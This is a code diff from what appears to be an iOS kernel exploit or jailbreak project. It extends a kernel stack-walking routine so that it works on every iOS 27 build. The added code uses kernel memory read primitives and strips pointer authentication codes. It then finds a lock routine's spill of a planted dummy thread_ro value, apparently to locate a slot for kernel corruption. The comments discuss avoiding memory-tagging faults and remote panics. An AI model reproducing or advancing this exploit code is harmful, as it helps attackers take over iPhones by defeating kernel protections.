@@ -1916,9 +1916,17 @@ static void rc_helper_slot_free(RCHelperSlot *slot)
 // `add fp, sp, #0x60`, so fp-0x48 is exactly x27's spill.
 static bool rc_ios27_h12_fast_tro_supported(void)
 {
+    // Round 47: the fast TRO discipline is profile-independent now. Every
+    // iOS 27 read is an ANE model load, so the legacy 4 KiB bulk page scan is
+    // no longer safe on any profile: a walk of the helper stack with a stale
+    // tag (the helper exits as soon as the dance settles) or a stripped tag
+    // is a kernel tag check fault, not a failed read (iPhone18,5 / 24A446
+    // remote panic). The bounded frame-chain walk below now also matches the
+    // lck_mtx_lock spill by the dummy thread_ro value itself, so it works on
+    // every build; the 24B156 return-address shortcut is kept first. The
+    // legacy page scan stays reserved for non-ANE carriers (iOS 17/18/26).
     if (!terminus_backend_is_active()) return false;
-    const char *profile = terminus_backend_profile_name();
-    return profile && strcmp(profile, "iphone12,3-24B156") == 0;
+    return true;
 }
 
 static uint64_t rc_ios27_iphone12_3_tro_slot(uint64_t kstack)
@@ -1942,6 +1950,13 @@ static uint64_t rc_ios27_iphone12_3_tro_slot(uint64_t kstack)
         kreadbuf(fp, frame, sizeof(frame));
         uint64_t prev = xpaci(*(uint64_t *)frame);
         uint64_t lr = xpaci(*(uint64_t *)(frame + 8));
+        // Round 47: match the spill by value too. lck_mtx_lock spills x28/x27
+        // at fp-0x50/fp-0x48, so the dummy thread_ro value at fp-0x48
+        // identifies the frame on every build, not just 24B156.
+        uint64_t spill = kread64(fp - 0x48ULL);
+        if (is_kaddr_valid(spill) && spill == g_RC_dummyThreadTro) {
+            return fp - 0x48;
+        }
         if (lr == wantLr) {
             return fp - 0x48;
         }
